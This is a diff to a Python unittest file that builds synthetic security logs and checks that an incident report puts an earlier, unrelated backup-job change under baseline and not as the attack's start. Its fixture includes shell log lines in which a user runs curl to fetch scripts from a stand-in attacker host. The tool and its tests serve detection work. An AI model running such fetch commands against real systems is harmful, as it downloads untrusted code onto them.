@@ -9,6 +9,9 @@ The story the report must tell (the known truth of the case):
 - day 9: a source that never held jdoe (vault audit) holds jdoe from that same address, with a spike;
 - two hours later: a shell source never seen before holds a session of jdoe from that address and a download from it;
 - day 12: a mail source never seen before holds jdoe, with no other entity in common (it links to nothing).
+- day 2 (field digest, 2026-12-11: "the initial entry makes no sense"): a backup source never seen before holds jdoe,
+  with a spike, on a host nothing else names: a change before the chain that shares nothing with it is baseline,
+  never how it started.
 """
 import json
 import re
@@ -51,7 +54,8 @@ def build_story(src):
     raws = {"web__access": ({"index": "web", "sourcetype": "access"}, []),
             "vault__audit": ({"index": "vault", "sourcetype": "audit"}, []),
             "os__shell": ({"index": "os", "sourcetype": "shell"}, []),
-            "mail__smtp": ({"index": "mail", "sourcetype": "smtp"}, [])}
+            "mail__smtp": ({"index": "mail", "sourcetype": "smtp"}, []),
+            "backup__jobs": ({"index": "backup", "sourcetype": "jobs"}, [])}
     w = raws["web__access"][1]
     for h in range(0, DAYS * 24, 6):                               # baseline: jdoe at work, all period
         w.append(web(h, 5, OFFICE, f"/portal/home?user={KEY}"))
@@ -70,6 +74,9 @@ def build_story(src):
     for i in range(12):
         s.append({"_time": iso(218, 5 + i), "host": "app-02", "index": "os", "sourcetype": "shell",
                   "_raw": f"sudo: {KEY} : TTY=pts/0 ; COMMAND=/usr/bin/curl -s http://{ATTACKER}/x{i}.sh"})
+    for i in range(30):                                            # day 2: unrelated, before the chain
+        raws["backup__jobs"][1].append({"_time": iso(50, i), "host": "bk-01", "index": "backup", "sourcetype": "jobs",
+                                        "_raw": f"job=nightly-{i} owner={KEY} status=done"})
     raws["mail__smtp"][1].append({"_time": iso(290, 0), "host": "mx-01", "index": "mail", "sourcetype": "smtp",
                                   "_raw": f"from=<{KEY}@corp.example> size=2048 status=sent"})
     st1 = {}
@@ -151,6 +158,14 @@ class StoryTest(unittest.TestCase):
         self.assertEqual(len(base), 1, self.story)
         self.assertIn("web · access", base[0])
         self.assertIn("Path traversal", base[0])
+
+    def test_an_unrelated_earlier_change_is_baseline_not_the_start(self):     # Z4 (field digest)
+        self.assertIn("web · access", self.lines[0])
+        self.assertNotIn("backup · jobs", "\n".join(self.lines))
+        base = next(ln for ln in self.story.splitlines() if ln.startswith("Baseline"))
+        self.assertIn("backup · jobs", base)
+        summ = section(self.md, "## Summary")
+        self.assertNotIn("backup", next(ln for ln in summ.splitlines() if "How it started" in ln))
 
     def kinds_of(self, needle):
         """The kind lines (indented bullets) under the numbered line holding needle."""
